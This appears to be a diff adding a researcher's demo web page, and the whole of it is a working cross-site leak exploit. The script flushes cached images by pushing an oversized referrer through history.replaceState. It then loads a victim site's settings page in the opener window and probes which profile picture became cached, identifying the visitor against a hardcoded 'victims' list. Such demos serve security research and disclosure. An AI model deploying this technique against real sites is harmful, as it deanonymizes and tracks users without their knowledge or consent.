@@ -1,0 +1,106 @@
+<html lang="en-us">
+    <head>
+        <meta charset="utf-8" />
+        <meta name="HandheldFriendly" content="True" />
+        <meta name="MobileOptimized" content="320" />
+        <meta name="viewport" content="width=device-width, initial-scale=1" />
+        <title>demo</title>
+        <link rel="stylesheet" href="//polict.net/style.css"/>
+        <script type="text/javascript" src="/nightmode.js"></script>
+        <script>
+            const target_win = window.opener || alert("background page must remain open");
+            const original_win_url = window.opener.location.href;
+    
+            var timerVar;
+            var totalSeconds = 0;
+            var minute, seconds, totalSeconds;
+            function countTimer() {
+                ++totalSeconds;
+                minute = Math.floor(totalSeconds/60);
+                seconds = totalSeconds - (minute*60);
+    
+                timer.innerText = "timer: " + ((minute < 10) ? "0"  + minute : minute) 
+                + ":" + ((seconds < 10) ? "0" + seconds : seconds);
+            }
+    
+            function restartTimer(){
+                minute = 0;
+                totalSeconds = 0;
+                timerVar = setInterval(countTimer, 1000);
+            }
+    
+            function sleep(ms) {
+                return new Promise(resolve => setTimeout(resolve, ms));
+            }
+    
+            async function test(leak_endpoint, targets){
+                // step 0: flush all the cache
+                // push malformed referrer header in order to invalidate the cache
+                history.replaceState(1,1,Array(9e4));
+                for(let target of targets){
+                    await fetch(target["url"], {cache: "reload", mode: "no-cors"})
+                    .catch(e=>console.error(e));
+                };
+                // pop malformed referrer header
+                history.replaceState(1,1,"controller.html");
+    
+                // step 1: load leaking page
+                target_win.location.href = leak_endpoint;
+                await sleep(3133.7); // slow network anyone? ¯\_(ツ)_/¯
+                target_win.location.href = original_win_url;
+    
+                // step 2: check if image was loaded
+                history.replaceState(1,1,Array(9e4));
+                var found = false;
+                for(let target of targets){
+                    try {
+                        if(!found){
+                            var img = new Image();
+                            img.src = target["url"];
+                            await new Promise((r, e)=>{img.onerror=e;img.onload=r;});
+                            // step 3: if we got here it means the image loaded
+                            msg.innerText = "found: you are " + target["name"]
+                            found = true;
+                        }
+                    } catch(e) {
+                        log.innerText = "looks like you aren't " + target["name"] + "...";
+                    } 
+                };
+                found? log.innerText = "found in ^ minutes:seconds" : msg.innerText = "not found";
+                clearInterval(timerVar);
+                
+                history.replaceState(1,1,"controller.html");
+            };
+    
+            var exploit_user = async function(targets = undefined){
+                log.innerText = "started, flushing the cache...";
+    
+                if(targets.length < 1) 
+                    targets = [{
+                        "name":"that one",
+                        "url":prompt(`enter profile picture url, eg https://unsafe.polict.net/demo-web-tracking/alice.jpg`).trim()
+                        }];
+                
+                restartTimer();
+                msg.innerText = "checking, wait for the result...";
+                await test("https://unsafe.polict.net/demo-web-tracking/settings", targets);
+            };
+    
+            const victims = [
+                {"name":"tim", "url":"https://unsafe.polict.net/demo-web-tracking/tim.jpg"},
+                {"name":"alice", "url":"https://unsafe.polict.net/demo-web-tracking/alice.jpg"},
+                {"name":"tom", "url":"https://unsafe.polict.net/demo-web-tracking/tom.png"}
+            ]
+        </script>
+    </head>
+    <body class="sans-serif w-90 w-60-ns center center-ns mv2 mv5-ns">
+        <section id="main" class="mt5">
+            <h1 id=msg>ready</h1>
+            <h3 id=timer></h3>
+            <p id=log>logs will appear here</p>
+            <button style="width:160px;height:160px" onclick="exploit_user(victims)">check hardcoded list (see source)</button>
+            <p>
+            <button style="width:160px;height:160px" onclick="exploit_user([])">check specific user</button>
+        </section>
+    </body>
+</html>
